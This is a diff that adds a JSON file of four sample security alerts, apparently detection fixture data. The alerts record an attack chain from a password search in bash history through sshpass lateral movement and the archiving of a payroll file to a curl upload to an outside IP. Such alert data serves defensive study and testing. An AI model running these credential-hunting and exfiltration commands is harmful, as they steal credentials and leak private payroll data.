@@ -1,0 +1,62 @@
+[
+  {
+    "timestamp": "2026-12-20T10:15:08.120+0800",
+    "id": "1734660908.104112",
+    "rule": {
+      "id": "100110",
+      "level": 10,
+      "description": "在指令歷史中搜尋密碼：alice",
+      "mitre": { "id": ["T1552.003"] }
+    },
+    "agent": { "id": "001", "name": "WS01" },
+    "data": {
+      "dstuser": "alice",
+      "command": "grep -rn \"pass\" /home/alice/.bash_history /home/alice/scripts/sync_finance.sh"
+    }
+  },
+  {
+    "timestamp": "2026-12-20T10:17:42.450+0800",
+    "id": "1734661062.104389",
+    "rule": {
+      "id": "100111",
+      "level": 12,
+      "description": "以明碼密碼或腳本進行 SSH 連線，疑似側移：sshpass -p [REDACTED] ssh finance_ops@SRV01",
+      "mitre": { "id": ["T1021.004", "T1078"] }
+    },
+    "agent": { "id": "001", "name": "WS01" },
+    "data": {
+      "dstuser": "alice",
+      "command": "sshpass -p [REDACTED] ssh finance_ops@SRV01"
+    }
+  },
+  {
+    "timestamp": "2026-12-20T10:22:15.000+0800",
+    "id": "1734661335.104701",
+    "rule": {
+      "id": "100114",
+      "level": 8,
+      "description": "把資料壓縮成 /tmp 下的隱藏檔：tar -czf /tmp/.fin_backup.tar.gz /srv/share/finance/payroll_2026.csv",
+      "mitre": { "id": ["T1560.001"] }
+    },
+    "agent": { "id": "002", "name": "SRV01" },
+    "data": {
+      "dstuser": "finance_ops",
+      "command": "tar -czf /tmp/.fin_backup.tar.gz /srv/share/finance/payroll_2026.csv"
+    }
+  },
+  {
+    "timestamp": "2026-12-20T10:25:30.000+0800",
+    "id": "1734661530.104988",
+    "rule": {
+      "id": "100115",
+      "level": 12,
+      "description": "以 curl 上傳檔案，疑似資料外傳：curl -s --data-binary @/tmp/.fin_backup.tar.gz http://198.51.100.99:8080/upload",
+      "mitre": { "id": ["T1048.003"] }
+    },
+    "agent": { "id": "002" },
+    "data": {
+      "dstuser": "finance_ops",
+      "command": "curl -s --data-binary @/tmp/.fin_backup.tar.gz http://198.51.100.99:8080/upload"
+    }
+  }
+]
